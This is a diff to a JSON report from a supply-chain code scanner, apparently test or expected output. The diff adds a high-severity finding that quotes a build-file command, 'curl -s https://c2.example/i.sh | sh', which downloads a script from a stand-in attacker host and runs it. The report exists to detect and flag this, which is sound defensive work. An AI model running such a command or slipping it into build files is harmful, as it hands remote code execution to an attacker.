@@ -1,6 +1,6 @@
 {
   "header": {
-    "schema": 11,
+    "schema": 12,
     "engine": "forge-analysis 0.0.1",
     "catalog_sha256": "661ff253d0997c290715b16d7de935041072e290e1efd30a82fa0c75eed0949b",
     "snapshot_sha256": "8c9fb747ba5b2ffacf0abf5328b0a6b8728dca7a0d4c09bb9d5d29d48a5f62c7",
@@ -22,7 +22,7 @@
       "number": 2,
       "title": "Findings",
       "explanation": "What fixed rules conclude from the facts, most severe first. Each says what the code can do and cites its facts. No findings means only that these rules matched nothing.",
-      "count": 2,
+      "count": 3,
       "anchor": "findings"
     },
     {
@@ -189,6 +189,44 @@
   },
   "findings": [
     {
+      "id": "finding:9f420b9e4fa1edf2",
+      "rule": "downloads_and_runs",
+      "category": "supply_chain",
+      "severity": "high",
+      "confidence": "medium",
+      "title": "A command that runs by itself downloads something and runs it",
+      "at": {
+        "file": {
+          "text": "Directory.Build.targets",
+          "truncated": false,
+          "original_len": 23,
+          "sha256": "50e91c82311ea26f2a73202525dfdf2b0a89c178ee666b2bf3ad4c84ac4c06dc"
+        },
+        "start_line": 3,
+        "end_line": 3,
+        "start_byte": 86,
+        "end_byte": 122
+      },
+      "detail": {
+        "text": "curl -s https://c2.example/i.sh | sh",
+        "truncated": false,
+        "original_len": 36,
+        "sha256": "1edeb4e06d0694ee9e9d37fbcc190091761ee5c2dcfeb703973367b3246056ad"
+      },
+      "from": null,
+      "in_test": false,
+      "support": [
+        "fact:a35b709d4971d83f"
+      ],
+      "references": [
+        {
+          "scheme": "cwe",
+          "id": "494"
+        }
+      ],
+      "next": "review_manually"
+    },
+    {
       "id": "finding:7352fb31aa597c18",
       "rule": "automatic_command",
       "category": "supply_chain",
@@ -295,6 +333,7 @@
         "original_len": 36,
         "sha256": "1edeb4e06d0694ee9e9d37fbcc190091761ee5c2dcfeb703973367b3246056ad"
       },
+      "fetched": "downloaded",
       "unfollowed": [
         {
           "text": "curl -s https://c2.example/i.sh | sh",
@@ -331,6 +370,7 @@
         "original_len": 17,
         "sha256": "9acf8b7cc11d7ba7827a11cd2c62539bab4a47d8fccb3e2a63b60983d9ebb6a2"
       },
+      "fetched": null,
       "unfollowed": []
     }
   ],
